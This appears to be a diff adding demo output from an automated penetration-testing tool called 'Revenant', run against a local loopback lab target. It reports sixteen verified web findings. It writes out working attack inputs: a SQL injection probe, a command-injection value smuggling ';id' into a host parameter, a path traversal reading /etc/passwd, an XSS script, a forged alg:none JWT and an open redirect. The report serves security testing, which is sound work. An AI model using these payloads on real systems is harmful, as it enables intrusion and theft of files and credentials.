@@ -1,0 +1,230 @@
+REVENANT DEMO // AUTHORIZED LAB TESTING ONLY
+Engagement : Local lab demo
+Target     : http://127.0.0.1:36837/
+Scope      : http://127.0.0.1:36837, 127.0.0.1, example.test
+Status     : completed (lab stopped)
+Elapsed    : 0.10s
+
+Revenant Management Dashboard
+==============================
+Engagement: Local lab demo
+Authorized by: Lab owner
+Scope targets: http://127.0.0.1:36837, 127.0.0.1, example.test
+Authorized lab testing only - local loopback demo target.
+
+Operation
+---------
+  Target  : http://127.0.0.1:36837/
+  Engine  : demo
+  State   : COMPLETED
+  Elapsed : 72ms
+  PID     : -
+  Graph: 16 fact(s), 0 intent(s) (0 done, 0 open, 0 claimed, 0 blocked), 0 hint(s)
+
+Operators
+---------
++-------------+------------------+--------+------------+
+| Operator    | Phase            | Status | Progress   |
++-------------+------------------+--------+------------+
+| Recon       | Reconnaissance   | done   | 1/1 (100%) |
+| Scanner     | Discovery        | done   | 2/2 (100%) |
+| Exploiter   | Initial Access   | done   | 1/1 (100%) |
+| Infiltrator | Lateral Movement | done   | 1/1 (100%) |
+| Exfiltrator | Exfiltration     | done   | 1/1 (100%) |
+| Ghost       | Persistence      | done   | 1/1 (100%) |
+| Coordinator | C2               | done   | 2/2 (100%) |
+| Analyst     | Reporting        | done   | 1/1 (100%) |
++-------------+------------------+--------+------------+
+
+Findings by severity
+---------------------
++----------+-------+
+| Severity | Count |
++----------+-------+
+| Critical | 3     |
+| High     | 4     |
+| Medium   | 6     |
+| Low      | 3     |
+| Info     | 0     |
+| Total    | 16    |
++----------+-------+
+Verified: 16 finding(s)
+
+Findings detail
+---------------
+[CRITICAL] Error-based SQL injection
+  URL      : GET http://127.0.0.1:36837/search?q=1' -> HTTP 500
+  Verified : yes (verified)
+  Details  : SQL syntax error leakage from the search parameter.
+  Evidence : SQL syntax
+
+[CRITICAL] OS command injection (safe echo proof)
+  URL      : GET http://127.0.0.1:36837/ping?host=127.0.0.1%3Bid%3Becho%20INJECTED-ECHO-PROOF ->
+             HTTP 200
+  Verified : yes (verified)
+  Details  : Shell metacharacters reach a command execution sink.
+  Evidence : INJECTED-ECHO-PROOF
+
+[CRITICAL] JWT alg:none accepted
+  URL      : GET
+             http://127.0.0.1:36837/api/auth?token=eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJzdWIiOiJkZ
+             W1vIn0. -> HTTP 200
+  Verified : yes (verified)
+  Details  : A JWT with alg:none and an empty signature is accepted.
+  Evidence : "alg":"none"
+
+[HIGH] Reflected XSS
+  URL      : GET http://127.0.0.1:36837/greet?name=%3Cscript%3Ealert(1)%3C%2Fscript%3E -> HTTP 200
+  Verified : yes (verified)
+  Details  : Unescaped user input reflected into the HTML response.
+  Evidence : <script>alert(1)</script>
+
+[HIGH] Path traversal / local file read
+  URL      : GET http://127.0.0.1:36837/files?file=..%2F..%2F..%2F..%2Fetc%2Fpasswd -> HTTP 200
+  Verified : yes (verified)
+  Details  : File parameter allows reading outside the web root.
+  Evidence : root:x:0:0
+
+[HIGH] Exposed .env secret file
+  URL      : GET http://127.0.0.1:36837/.env -> HTTP 200
+  Verified : yes (verified)
+  Details  : The .env configuration file is publicly readable.
+  Evidence : DEMO_API_KEY
+
+[HIGH] Admin endpoint missing authentication (IDOR)
+  URL      : GET http://127.0.0.1:36837/api/admin -> HTTP 200
+  Verified : yes (verified)
+  Details  : The /api/admin endpoint returns admin data without auth.
+  Evidence : "admin":true
+
+[MEDIUM] Open redirect
+  URL      : GET http://127.0.0.1:36837/redirect?next=https%3A%2F%2Fevil.example%2F -> HTTP 302
+  Verified : yes (verified)
+  Details  : next parameter redirects to an arbitrary external origin.
+  Evidence : location: https://evil.example/
+
+[MEDIUM] Missing clickjacking protection
+  URL      : GET http://127.0.0.1:36837/ -> HTTP 200
+  Verified : yes (verified)
+  Details  : Responses omit both X-Frame-Options and frame-ancestors CSP.
+  Evidence : x-frame-options: absent
+
+[MEDIUM] Permissive CORS with credentials
+  URL      : GET http://127.0.0.1:36837/api/profile -> HTTP 200
+  Verified : yes (verified)
+  Details  : Arbitrary Origin is reflected with credentials allowed.
+  Evidence : access-control-allow-origin: https://evil.example
+
+[MEDIUM] Session cookie missing HttpOnly
+  URL      : GET http://127.0.0.1:36837/login -> HTTP 200
+  Verified : yes (verified)
+  Details  : Session cookie is set without the HttpOnly flag.
+  Evidence : Set-Cookie missing: HttpOnly
+
+[MEDIUM] Exposed server-status directory listing
+  URL      : GET http://127.0.0.1:36837/server-status -> HTTP 200
+  Verified : yes (verified)
+  Details  : /server-status exposes a directory listing.
+  Evidence : Directory listing
+
+[MEDIUM] TRACE method enabled
+  URL      : TRACE http://127.0.0.1:36837/ -> HTTP 200
+  Verified : yes (verified)
+  Details  : The server answers TRACE requests by echoing them.
+  Evidence : TRACE-EVIL-OK
+
+[LOW] Missing Content-Security-Policy
+  URL      : GET http://127.0.0.1:36837/ -> HTTP 200
+  Verified : yes (verified)
+  Details  : Responses omit a Content-Security-Policy header.
+  Evidence : content-security-policy: absent
+
+[LOW] Missing X-Content-Type-Options
+  URL      : GET http://127.0.0.1:36837/ -> HTTP 200
+  Verified : yes (verified)
+  Details  : Responses omit the X-Content-Type-Options: nosniff header.
+  Evidence : x-content-type-options: absent
+
+[LOW] Session cookie missing SameSite
+  URL      : GET http://127.0.0.1:36837/login -> HTTP 200
+  Verified : yes (verified)
+  Details  : Session cookie is set without the SameSite attribute.
+  Evidence : Set-Cookie missing: SameSite
+
+
+Proof chain
+-----------
+Verified facts: 16 / 16 reproduced
+#01 [critical] Error-based SQL injection
+    GET http://127.0.0.1:36837/search?q=1'
+    first ✓ / second ✓ / proof ✓ · first:3a2c4a5683 · second:3a2c4a5683
+#02 [high] Reflected XSS
+    GET http://127.0.0.1:36837/greet?name=%3Cscript%3Ealert(1)%3C%2Fscript%3E
+    first ✓ / second ✓ / proof ✓ · first:9897e87a07 · second:9897e87a07
+#03 [critical] OS command injection (safe echo proof)
+    GET http://127.0.0.1:36837/ping?host=127.0.0.1%3Bid%3Becho%20INJECTED-ECHO-PROOF
+    first ✓ / second ✓ / proof ✓ · first:b1497e9a0d · second:b1497e9a0d
+#04 [high] Path traversal / local file read
+    GET http://127.0.0.1:36837/files?file=..%2F..%2F..%2F..%2Fetc%2Fpasswd
+    first ✓ / second ✓ / proof ✓ · first:0065b9c4f8 · second:0065b9c4f8
+#05 [medium] Open redirect
+    GET http://127.0.0.1:36837/redirect?next=https%3A%2F%2Fevil.example%2F
+    first ✓ / second ✓ / proof ✓ · first:1594dfd5fb · second:1594dfd5fb
+#06 [low] Missing Content-Security-Policy
+    GET http://127.0.0.1:36837/
+    first ✓ / second ✓ / proof ✓ · first:16c00a8304 · second:16c00a8304
+#07 [low] Missing X-Content-Type-Options
+    GET http://127.0.0.1:36837/
+    first ✓ / second ✓ / proof ✓ · first:16c00a8304 · second:16c00a8304
+#08 [medium] Missing clickjacking protection
+    GET http://127.0.0.1:36837/
+    first ✓ / second ✓ / proof ✓ · first:16c00a8304 · second:16c00a8304
+#09 [medium] Permissive CORS with credentials
+    GET http://127.0.0.1:36837/api/profile
+    first ✓ / second ✓ / proof ✓ · first:a72929023f · second:a72929023f
+#10 [medium] Session cookie missing HttpOnly
+    GET http://127.0.0.1:36837/login
+    first ✓ / second ✓ / proof ✓ · first:d7ffbee7c3 · second:d7ffbee7c3
+#11 [low] Session cookie missing SameSite
+    GET http://127.0.0.1:36837/login
+    first ✓ / second ✓ / proof ✓ · first:d7ffbee7c3 · second:d7ffbee7c3
+#12 [high] Exposed .env secret file
+    GET http://127.0.0.1:36837/.env
+    first ✓ / second ✓ / proof ✓ · first:767b9862ab · second:767b9862ab
+#13 [medium] Exposed server-status directory listing
+    GET http://127.0.0.1:36837/server-status
+    first ✓ / second ✓ / proof ✓ · first:6b5e8c6bf7 · second:6b5e8c6bf7
+#14 [medium] TRACE method enabled
+    TRACE http://127.0.0.1:36837/
+    first ✓ / second ✓ / proof ✓ · first:98271fa2a8 · second:98271fa2a8
+#15 [critical] JWT alg:none accepted
+    GET http://127.0.0.1:36837/api/auth?token=eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJzdWIiOiJkZW1vIn0.
+    first ✓ / second ✓ / proof ✓ · first:150e56f676 · second:150e56f676
+#16 [high] Admin endpoint missing authentication (IDOR)
+    GET http://127.0.0.1:36837/api/admin
+    first ✓ / second ✓ / proof ✓ · first:185754afc5 · second:185754afc5
+
+Evidence exports
+----------------
+  SARIF: /opt/revenant/demo-out/revenant.sarif
+  JSON : /opt/revenant/demo-out/evidence.json
+  HTML : /opt/revenant/demo-out/report.html
+  Verified count: 16
+
+Recent findings
+---------------
+  - [high] Exposed .env secret file (observed)
+  - [medium] Exposed server-status directory listing (observed)
+  - [medium] TRACE method enabled (observed)
+  - [critical] JWT alg:none accepted (observed)
+  - [high] Admin endpoint missing authentication (IDOR) (observed)
+
+Recent steps
+------------
+  - recon: completed
+  - auth: completed
+  - exploit: completed
+  - authz: completed
+  - proof: completed
+
+16 real bugs · 16 reproduced · strict two-run proof · 0.10s
